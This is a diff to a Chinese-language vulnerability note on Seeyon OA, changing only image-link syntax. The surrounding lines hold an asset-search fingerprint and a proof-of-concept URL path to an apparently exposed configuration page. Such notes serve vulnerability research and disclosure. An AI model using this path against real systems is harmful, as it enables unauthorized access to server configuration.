@@ -11,10 +11,10 @@ body="yyoa" && app="致远互联-OA"
 ## 漏洞复现
 
 登录页面
-![[CleanShot2024-09-21at19.54.36@2x.png]]
+![](images/CleanShot2024-09-21at19.54.36@2x.png)
 验证POC
 ```
 /yyoa/ext/trafaxserver/SystemManage/config.jsp
 ```
 
-![[CleanShot2024-09-21at19.55.13@2x.png]]
+![](images/CleanShot2024-09-21at19.55.13@2x.png)
